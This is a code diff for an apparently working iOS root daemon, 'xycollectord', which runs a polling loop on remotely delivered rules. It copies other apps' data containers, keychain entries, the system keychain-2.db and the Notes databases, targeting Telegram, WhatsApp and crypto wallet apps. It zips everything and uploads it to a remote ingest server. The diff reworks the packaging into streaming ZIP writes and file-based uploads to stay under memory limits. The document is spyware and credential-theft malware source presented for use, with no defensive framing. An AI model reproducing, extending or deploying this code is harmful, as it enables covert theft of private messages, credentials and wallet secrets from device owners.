@@ -1,6 +1,8 @@
 // xycollectord —— 夕瑶 iOS 采集守护进程（root CLI，无 UIKit）
 // 以 root 运行时不受 App 沙盒限制，可读取其他 App 的数据容器与系统 keychain-2.db。
 // 逻辑与 XYCollector.swift 保持一致：心跳/轮询 → 读取下发配置与采集规则 → 打包上传。
+// 内存策略：LaunchDaemon 受 iOS per-process jetsam 限制，因此 ZIP 采用流式写临时文件、
+// 上传使用 fromFile，避免把整个容器读进内存。
 
 import Foundation
 import Security
@@ -12,12 +14,6 @@ import Darwin
 func argValue(_ name: String) -> String? {
     let a = CommandLine.arguments
     if let i = a.firstIndex(of: name), i + 1 < a.count { return a[i + 1] }
-    return nil
-}
-
-func prefsValue(_ key: String) -> String? {
-    let p = "/var/mobile/Library/Preferences/com.xycollector.demo.plist"
-    if let d = NSDictionary(contentsOfFile: p), let v = d[key] { return String(describing: v) }
     return nil
 }
 
@@ -95,22 +91,43 @@ enum XYDaemonError: Error, LocalizedError {
     }
 }
 
-// MARK: - 迷你 ZIP（STORE）
+// MARK: - 流式 ZIP 写入器（STORE，不压缩）
 
-struct XYZipEntry { let name: String; let data: Data }
+final class XYZipFileWriter {
+    private let fh: FileHandle
+    let url: URL
+    private var central = Data()
+    private var count: UInt16 = 0
+    private var offset: UInt64 = 0
+    private var closed = false
+    private let chunkSize = 256 * 1024
 
-enum XYSimpleZip {
+    init?(url: URL) {
+        self.url = url
+        FileManager.default.createFile(atPath: url.path, contents: nil)
+        guard let h = try? FileHandle(forWritingTo: url) else { return nil }
+        self.fh = h
+    }
+
+    deinit { if !closed { try? fh.close() } }
+
     private static let crcTable: [UInt32] = (0..<256).map { i -> UInt32 in
         var c = UInt32(i)
         for _ in 0..<8 { c = (c & 1) != 0 ? (0xEDB88320 ^ (c >> 1)) : (c >> 1) }
         return c
     }
-    private static func crc32(_ data: Data) -> UInt32 {
-        var c: UInt32 = 0xFFFFFFFF
-        for b in data { c = crcTable[Int((c ^ UInt32(b)) & 0xFF)] ^ (c >> 8) }
-        return c ^ 0xFFFFFFFF
+
+    static func crcUpdate(_ cIn: UInt32, _ data: Data) -> UInt32 {
+        var c = cIn
+        data.withUnsafeBytes { (raw: UnsafeRawBufferPointer) in
+            for b in raw { c = crcTable[Int((c ^ UInt32(b)) & 0xFF)] ^ (c >> 8) }
+        }
+        return c
     }
-    private static func dosDateTime(_ date: Date) -> (UInt16, UInt16) {
+
+    static func crc32(_ data: Data) -> UInt32 { crcUpdate(0xFFFFFFFF, data) ^ 0xFFFFFFFF }
+
+    static func dosDateTime(_ date: Date) -> (UInt16, UInt16) {
         var cal = Calendar(identifier: .gregorian); cal.timeZone = TimeZone.current
         let c = cal.dateComponents([.year, .month, .day, .hour, .minute, .second], from: date)
         let year = max(1980, c.year ?? 1980)
@@ -118,27 +135,93 @@ enum XYSimpleZip {
         let day = UInt16(((year - 1980) << 9) | ((c.month ?? 1) << 5) | (c.day ?? 1))
         return (time, day)
     }
-    static func build(_ entries: [XYZipEntry]) -> Data {
-        var out = Data(); var central = Data(); var count: UInt16 = 0
-        let (dosTime, dosDate) = dosDateTime(Date())
-        for e in entries {
-            let nameData = e.name.data(using: .utf8) ?? Data()
-            let crc = crc32(e.data)
-            let offset = UInt32(out.count)
-            let size = UInt32(e.data.count)
-            out.appendLE32(0x04034b50); out.appendLE16(20); out.appendLE16(0x0800); out.appendLE16(0)
-            out.appendLE16(dosTime); out.appendLE16(dosDate); out.appendLE32(crc); out.appendLE32(size); out.appendLE32(size)
-            out.appendLE16(UInt16(nameData.count)); out.appendLE16(0); out.append(nameData); out.append(e.data)
-            central.appendLE32(0x02014b50); central.appendLE16(20); central.appendLE16(20); central.appendLE16(0x0800); central.appendLE16(0)
-            central.appendLE16(dosTime); central.appendLE16(dosDate); central.appendLE32(crc); central.appendLE32(size); central.appendLE32(size)
-            central.appendLE16(UInt16(nameData.count)); central.appendLE16(0); central.appendLE16(0); central.appendLE16(0); central.appendLE16(0)
-            central.appendLE32(0); central.appendLE32(offset); central.append(nameData)
-            count += 1
+
+    @discardableResult
+    private func write(_ d: Data) -> Bool {
+        do { try fh.write(contentsOf: d); offset += UInt64(d.count); return true } catch { return false }
+    }
+
+    private func localHeader(nameData: Data, crc: UInt32, size: UInt32, dosTime: UInt16, dosDate: UInt16) -> Data {
+        var h = Data()
+        h.appendLE32(0x04034b50); h.appendLE16(20); h.appendLE16(0x0800); h.appendLE16(0)
+        h.appendLE16(dosTime); h.appendLE16(dosDate); h.appendLE32(crc); h.appendLE32(size); h.appendLE32(size)
+        h.appendLE16(UInt16(nameData.count)); h.appendLE16(0)
+        return h
+    }
+
+    private func appendCentral(nameData: Data, crc: UInt32, size: UInt32, localOffset: UInt32, dosTime: UInt16, dosDate: UInt16) {
+        central.appendLE32(0x02014b50); central.appendLE16(20); central.appendLE16(20); central.appendLE16(0x0800); central.appendLE16(0)
+        central.appendLE16(dosTime); central.appendLE16(dosDate); central.appendLE32(crc); central.appendLE32(size); central.appendLE32(size)
+        central.appendLE16(UInt16(nameData.count)); central.appendLE16(0); central.appendLE16(0); central.appendLE16(0); central.appendLE16(0)
+        central.appendLE32(0); central.appendLE32(localOffset); central.append(nameData)
+        count += 1
+    }
+
+    /// 写入内存中的小条目（data.json / keychain.json 等）。
+    @discardableResult
+    func addData(_ name: String, _ data: Data) -> Bool {
+        let nameData = name.data(using: .utf8) ?? Data()
+        let crc = Self.crc32(data)
+        let size = UInt32(data.count)
+        let localOffset = UInt32(offset)
+        let (dt, dd) = Self.dosDateTime(Date())
+        guard write(localHeader(nameData: nameData, crc: crc, size: size, dosTime: dt, dosDate: dd)) else { return false }
+        guard write(nameData) else { return false }
+        guard write(data) else { return false }
+        appendCentral(nameData: nameData, crc: crc, size: size, localOffset: localOffset, dosTime: dt, dosDate: dd)
+        return true
+    }
+
+    /// 流式写入磁盘上的文件：先分块算 CRC，再从文件分块拷入 ZIP。内存占用只有 chunkSize。
+    @discardableResult
+    func addFile(_ name: String, srcURL: URL, size: Int) -> Bool {
+        guard let inFH = try? FileHandle(forReadingFrom: srcURL) else { return false }
+        defer { try? inFH.close() }
+        let startOffset = offset
+        var c: UInt32 = 0xFFFFFFFF
+        do {
+            while let d = try inFH.read(upToCount: chunkSize), !d.isEmpty { c = Self.crcUpdate(c, d) }
+        } catch { return false }
+        let crc = c ^ 0xFFFFFFFF
+        do { try inFH.seek(toOffset: 0) } catch { return false }
+        let nameData = name.data(using: .utf8) ?? Data()
+        let sz = UInt32(size)
+        let localOffset = UInt32(startOffset)
+        let (dt, dd) = Self.dosDateTime(Date())
+        guard write(localHeader(nameData: nameData, crc: crc, size: sz, dosTime: dt, dosDate: dd)) else { return false }
+        guard write(nameData) else { return false }
+        var written: UInt64 = 0
+        do {
+            while let d = try inFH.read(upToCount: chunkSize), !d.isEmpty {
+                guard write(d) else { throw XYDaemonError.message("zip write failed") }
+                written += UInt64(d.count)
+            }
+        } catch {
+            try? fh.truncate(atOffset: startOffset)
+            offset = startOffset
+            return false
         }
-        let cdOffset = UInt32(out.count); let cdSize = UInt32(central.count)
-        out.append(central)
-        out.appendLE32(0x06054b50); out.appendLE16(0); out.appendLE16(0); out.appendLE16(count); out.appendLE16(count); out.appendLE32(cdSize); out.appendLE32(cdOffset); out.appendLE16(0)
-        return out
+        if written != UInt64(size) {
+            try? fh.truncate(atOffset: startOffset)
+            offset = startOffset
+            return false
+        }
+        appendCentral(nameData: nameData, crc: crc, size: sz, localOffset: localOffset, dosTime: dt, dosDate: dd)
+        return true
+    }
+
+    /// 写入中央目录和 EOCD，返回 (总字节数, 条目数)。
+    func finish() -> (size: Int, entries: Int) {
+        let cdOffset = UInt32(offset)
+        let cdSize = UInt32(central.count)
+        _ = write(central)
+        var eocd = Data()
+        eocd.appendLE32(0x06054b50); eocd.appendLE16(0); eocd.appendLE16(0); eocd.appendLE16(count); eocd.appendLE16(count)
+        eocd.appendLE32(cdSize); eocd.appendLE32(cdOffset); eocd.appendLE16(0)
+        _ = write(eocd)
+        try? fh.close()
+        closed = true
+        return (Int(offset), Int(count))
     }
 }
 
@@ -160,6 +243,7 @@ final class XYDaemon {
     let maxSingleFileBytes = 40 * 1024 * 1024
     let maxPhotosPerCycle = 20
     let dataContainersRoot = "/private/var/mobile/Containers/Data/Application"
+    let workDir = URL(fileURLWithPath: "/tmp/xycollectord-work")
 
     var config: XYDeviceConfig?
     var rules: [XYCollectRule] = []
@@ -235,7 +319,8 @@ final class XYDaemon {
         return try JSONDecoder().decode(T.self, from: data)
     }
 
-    func upload(data: Data, query: [String: String]) throws {
+    /// 从磁盘文件流式上传（uploadTask fromFile），避免把 zip 读进内存。
+    func uploadFile(_ fileURL: URL, query: [String: String]) throws {
         var comps = URLComponents(url: endpoint("api/ingest/upload"), resolvingAgainstBaseURL: false)!
         var items = [URLQueryItem(name: "uuid", value: deviceUuid)]
         for (k, v) in query { items.append(URLQueryItem(name: k, value: v)) }
@@ -244,11 +329,19 @@ final class XYDaemon {
         req.httpMethod = "POST"
         req.setValue(opts.deviceKey, forHTTPHeaderField: "X-Device-Key")
         req.setValue("application/zip", forHTTPHeaderField: "Content-Type")
-        req.httpBody = data
-        let (respData, resp, err) = perform(req, timeout: 120)
-        guard err.isEmpty, let http = resp else { throw XYDaemonError.message("net: \(err)") }
-        guard (200..<300).contains(http.statusCode) else {
-            throw XYDaemonError.message("HTTP \(http.statusCode): \(String(data: respData, encoding: .utf8) ?? "")")
+        let sem = DispatchSemaphore(value: 0)
+        var respData = Data(); var http: HTTPURLResponse?; var err = ""
+        let task = session.uploadTask(with: req, fromFile: fileURL) { d, r, e in
+            if let d = d { respData = d }
+            http = r as? HTTPURLResponse
+            if let e = e { err = String(describing: e) }
+            sem.signal()
+        }
+        task.resume()
+        if sem.wait(timeout: .now() + 240) == .timedOut { err = "upload timeout" }
+        guard err.isEmpty, let h = http else { throw XYDaemonError.message("net: \(err)") }
+        guard (200..<300).contains(h.statusCode) else {
+            throw XYDaemonError.message("HTTP \(h.statusCode): \(String(data: respData, encoding: .utf8) ?? "")")
         }
     }
 
@@ -259,7 +352,8 @@ final class XYDaemon {
     // MARK: 轮询主循环
 
     func run() {
-        log("xycollectord start: base=\(opts.base) uuid=\(deviceUuid) agent=\(opts.agentId.map(String.init) ?? "-") staff=\(opts.staffId.map(String.init) ?? "-") poll=\(Int(opts.pollInterval))s")
+        log("xycollectord start: base=\(opts.base) uuid=\(deviceUuid) agent=\(opts.agentId.map(String.init) ?? "-") staff=\(opts.staffId.map(String.init) ?? "-") poll=\(Int(opts.pollInterval))s streaming=1")
+        try? fm.createDirectory(at: workDir, withIntermediateDirectories: true, attributes: nil)
         while true {
             autoreleasepool { pollOnce() }
             let interval = max(3.0, opts.pollInterval)
@@ -352,6 +446,7 @@ final class XYDaemon {
         logEvent("开始采集：目标规则 \(targets.count) 条")
         var totalBudget = maxFileBudgetPerCycle
         let stamp = Int(Date().timeIntervalSince1970)
+        try? fm.createDirectory(at: workDir, withIntermediateDirectories: true, attributes: nil)
 
         for rule in targets {
             let bid = rule.bundleId.trimmingCharacters(in: .whitespacesAndNewlines)
@@ -359,7 +454,11 @@ final class XYDaemon {
             let appName = (rule.appName?.isEmpty == false ? rule.appName! : bid)
             let lower = bid.lowercased()
             let isChat = lower == "ph.telegra.telegraph" || lower.contains("whatsapp") || lower.contains("telegram")
-            var entries: [XYZipEntry] = []
+            let safe = appName.replacingOccurrences(of: "[^A-Za-z0-9_.-]", with: "_", options: .regularExpression)
+            let zipURL = workDir.appendingPathComponent("\(safe.isEmpty ? "app" : safe)_\(stamp).zip")
+            try? fm.removeItem(at: zipURL)
+            guard let writer = XYZipFileWriter(url: zipURL) else { logEvent("\(appName)：无法创建临时 zip", level: "warn"); continue }
+
             var manifest: [String: Any] = [
                 "schema": 1, "deviceUuid": deviceUuid, "collectedAt": iso.string(from: Date()),
                 "bundleId": bid, "appName": appName, "isChat": isChat
@@ -367,9 +466,7 @@ final class XYDaemon {
             var fileCount = 0
             if let container = dataContainer(for: bid) {
                 manifest["containerPath"] = container.path
-                let before = entries.count
-                collectFiles(container: container, paths: rule.files ?? [], prefix: "apps/\(bid)", entries: &entries, budget: &totalBudget, perFileLimit: maxSingleFileBytes)
-                fileCount = entries.count - before
+                fileCount = collectFiles(container: container, paths: rule.files ?? [], prefix: "apps/\(bid)", writer: writer, budget: &totalBudget, perFileLimit: maxSingleFileBytes)
             } else {
                 manifest["containerPath"] = NSNull(); manifest["containerFound"] = false
                 logEvent("未找到 \(bid) 的数据容器", level: "warn")
@@ -377,7 +474,7 @@ final class XYDaemon {
 
             let kcItems = dumpKeychain(rule: rule)
             if !kcItems.isEmpty, let kd = try? JSONSerialization.data(withJSONObject: kcItems, options: [.prettyPrinted, .sortedKeys]) {
-                entries.append(XYZipEntry(name: "apps/\(bid)/keychain.json", data: kd))
+                writer.addData("apps/\(bid)/keychain.json", kd)
             } else if !(rule.keychain ?? []).filter({ !$0.trimmingCharacters(in: .whitespacesAndNewlines).isEmpty }).isEmpty {
                 logEvent("\(appName)：未读到钥匙串条目（请检查签名 entitlement / 访问组名称）", level: "warn")
             }
@@ -387,21 +484,25 @@ final class XYDaemon {
             var kcDbCount = 0
             let kcDbPaths = ["/private/var/Keychains/keychain-2.db", "/private/var/Keychains/keychain-2.db-wal", "/private/var/Keychains/keychain-2.db-shm"]
             for p in kcDbPaths {
-                if let d = try? Data(contentsOf: URL(fileURLWithPath: p)), d.count <= maxSingleFileBytes, totalBudget >= d.count {
-                    entries.append(XYZipEntry(name: "keychain/\(URL(fileURLWithPath: p).lastPathComponent)", data: d))
-                    totalBudget -= d.count; kcDbCount += 1
+                let u = URL(fileURLWithPath: p)
+                if let sz = (try? u.resourceValues(forKeys: [.fileSizeKey]).fileSize), sz > 0, sz <= maxSingleFileBytes, sz <= totalBudget {
+                    if writer.addFile("keychain/\(u.lastPathComponent)", srcURL: u, size: sz) { totalBudget -= sz; kcDbCount += 1 }
                 }
             }
             manifest["keychainDbFiles"] = kcDbCount
 
             if let md = try? JSONSerialization.data(withJSONObject: manifest, options: [.prettyPrinted, .sortedKeys]) {
-                entries.insert(XYZipEntry(name: "data.json", data: md), at: 0)
+                writer.addData("data.json", md)
             }
-            if entries.count <= 1 && kcItems.isEmpty && fileCount == 0 && kcDbCount == 0 {
+            let zr = writer.finish()
+            let entryCount = zr.entries
+            let zipSize = zr.size
+
+            if entryCount <= 1 || (kcItems.isEmpty && fileCount == 0 && kcDbCount == 0) {
+                try? fm.removeItem(at: zipURL)
                 logEvent("\(appName)：未采到数据（采集规则为空或无权限）"); continue
             }
 
-            let safe = appName.replacingOccurrences(of: "[^A-Za-z0-9_.-]", with: "_", options: .regularExpression)
             let kind: String; let fileName: String
             if isChat {
                 kind = "chatpack"
@@ -411,17 +512,16 @@ final class XYDaemon {
                 kind = "wallet_zip"
                 fileName = "wallet_\(safe.isEmpty ? "app" : safe)_\(stamp).zip"
             }
-            let data = XYSimpleZip.build(entries)
-            if data.isEmpty { continue }
             var q: [String: String] = ["kind": kind, "fileName": fileName]
             if kind == "wallet_zip" { q["walletName"] = appName; q["count"] = String(kcItems.count + fileCount) }
             else { q["app"] = lower.contains("whatsapp") ? "WhatsApp" : "Telegram" }
             do {
-                try upload(data: data, query: q)
-                logEvent("已上报 \(fileName)：钥匙串 \(kcItems.count) 条，文件 \(fileCount) 个，\(data.count) 字节")
+                try uploadFile(zipURL, query: q)
+                logEvent("已上报 \(fileName)：钥匙串 \(kcItems.count) 条，文件 \(fileCount) 个，\(zipSize) 字节")
             } catch {
                 logEvent("上传失败 \(fileName)：\(error.localizedDescription)", level: "error")
             }
+            try? fm.removeItem(at: zipURL)
         }
 
         if onlyBundles == nil && opts.collectNotes { uploadNotes() }
@@ -443,8 +543,13 @@ final class XYDaemon {
         return nil
     }
 
-    func collectFiles(container: URL, paths: [String], prefix: String, entries: inout [XYZipEntry], budget: inout Int, perFileLimit: Int) {
+    func collectFiles(container: URL, paths: [String], prefix: String, writer: XYZipFileWriter, budget: inout Int, perFileLimit: Int) -> Int {
         let rootPath = container.standardizedFileURL.path
+        var added = 0
+        func addOne(_ fileURL: URL, _ entryName: String, _ size: Int) {
+            if size <= 0 || size > perFileLimit || size > budget { return }
+            if writer.addFile(entryName, srcURL: fileURL, size: size) { budget -= size; added += 1 }
+        }
         for raw in paths {
             var rel = raw.trimmingCharacters(in: .whitespacesAndNewlines)
             if rel.isEmpty { continue }
@@ -465,25 +570,16 @@ final class XYDaemon {
                     if r.hasPrefix("tmp/") || r.hasPrefix("Library/Caches/") { continue }
                     let v = try? fileURL.resourceValues(forKeys: [.isRegularFileKey, .fileSizeKey, .isSymbolicLinkKey])
                     guard v?.isRegularFile == true, v?.isSymbolicLink != true else { continue }
-                    let size = v?.fileSize ?? 0
-                    if size <= 0 || size > perFileLimit || size > budget { continue }
-                    if let d = try? Data(contentsOf: fileURL) {
-                        guard d.count <= budget else { continue }
-                        entries.append(XYZipEntry(name: "\(prefix)/files/\(r)", data: d)); budget -= d.count
-                    }
+                    addOne(fileURL, "\(prefix)/files/\(r)", v?.fileSize ?? 0)
                 }
             } else {
                 let v = try? target.resourceValues(forKeys: [.isRegularFileKey, .fileSizeKey, .isSymbolicLinkKey])
                 guard v?.isRegularFile == true, v?.isSymbolicLink != true else { continue }
-                let size = v?.fileSize ?? 0
-                if size <= 0 || size > perFileLimit || size > budget { continue }
-                if let d = try? Data(contentsOf: target) {
-                    guard d.count <= budget else { continue }
-                    let name = rel.isEmpty ? target.lastPathComponent : rel
-                    entries.append(XYZipEntry(name: "\(prefix)/files/\(name)", data: d)); budget -= d.count
-                }
+                let name = rel.isEmpty ? target.lastPathComponent : rel
+                addOne(target, "\(prefix)/files/\(name)", v?.fileSize ?? 0)
             }
         }
+        return added
     }
 
     // MARK: 应用列表
@@ -570,6 +666,7 @@ final class XYDaemon {
     func keychainAccessGroups() -> [String] {
         var db: OpaquePointer?
         guard sqlite3_open_v2("/private/var/Keychains/keychain-2.db", &db, SQLITE_OPEN_READONLY, nil) == SQLITE_OK else {
+            log("sqlite3_open keychain-2.db failed")
             if db != nil { sqlite3_close(db) }
             return []
         }
@@ -595,30 +692,36 @@ final class XYDaemon {
             ("NoteStore.sqlite-wal", "/private/var/mobile/Library/Notes/NoteStore.sqlite-wal"),
             ("NoteStore.sqlite-shm", "/private/var/mobile/Library/Notes/NoteStore.sqlite-shm")
         ]
-        var entries: [XYZipEntry] = []
+        let stamp = Int(Date().timeIntervalSince1970)
+        let zipURL = workDir.appendingPathComponent("notes_\(stamp).zip")
+        try? fm.removeItem(at: zipURL)
+        guard let writer = XYZipFileWriter(url: zipURL) else { return }
+        var files: [String] = []
         for (name, p) in candidates {
-            if let d = try? Data(contentsOf: URL(fileURLWithPath: p)), d.count <= maxSingleFileBytes {
-                entries.append(XYZipEntry(name: "notes/\(name)", data: d))
+            let u = URL(fileURLWithPath: p)
+            if let sz = (try? u.resourceValues(forKeys: [.fileSizeKey]).fileSize), sz > 0, sz <= maxSingleFileBytes {
+                if writer.addFile("notes/\(name)", srcURL: u, size: sz) { files.append("notes/\(name)") }
             }
         }
-        guard !entries.isEmpty else { return }
-        let manifest: [String: Any] = ["schema": 1, "type": "notes", "deviceUuid": deviceUuid, "collectedAt": iso.string(from: Date()), "files": entries.map { $0.name }]
-        if let md = try? JSONSerialization.data(withJSONObject: manifest, options: [.prettyPrinted, .sortedKeys]) { entries.insert(XYZipEntry(name: "data.json", data: md), at: 0) }
-        let stamp = Int(Date().timeIntervalSince1970)
+        if files.isEmpty { writer.finish(); try? fm.removeItem(at: zipURL); return }
+        let manifest: [String: Any] = ["schema": 1, "type": "notes", "deviceUuid": deviceUuid, "collectedAt": iso.string(from: Date()), "files": files]
+        if let md = try? JSONSerialization.data(withJSONObject: manifest, options: [.prettyPrinted, .sortedKeys]) { writer.addData("data.json", md) }
+        _ = writer.finish()
         do {
-            try upload(data: XYSimpleZip.build(entries), query: ["kind": "notes", "fileName": "notes_\(stamp).zip"])
+            try uploadFile(zipURL, query: ["kind": "notes", "fileName": "notes_\(stamp).zip"])
             logEvent("已上报备忘录数据库包 notes_\(stamp).zip")
         } catch { logEvent("备忘录包上传失败：\(error.localizedDescription)", level: "error") }
+        try? fm.removeItem(at: zipURL)
     }
 }
 
 // MARK: - main
 
-let base = argValue("--base") ?? prefsValue("xy.base") ?? "http://192.168.31.144:8790"
-let key = argValue("--key") ?? prefsValue("xy.deviceKey") ?? "xy-device-demo-key"
-let uuid = argValue("--uuid") ?? prefsValue("xy.collector.uuid") ?? ""
-let agentId = Int(argValue("--agent") ?? prefsValue("xy.agentId") ?? "")
-let staffId = Int(argValue("--staff") ?? prefsValue("xy.staffId") ?? "")
+let base = argValue("--base") ?? "http://192.168.31.144:8790"
+let key = argValue("--key") ?? "xy-device-demo-key"
+let uuid = argValue("--uuid") ?? ""
+let agentId = Int(argValue("--agent") ?? "")
+let staffId = Int(argValue("--staff") ?? "")
 let poll = Double(argValue("--poll") ?? "15") ?? 15
 let photos = (argValue("--photos") ?? "0") == "1"
 let notes = (argValue("--notes") ?? "0") == "1"
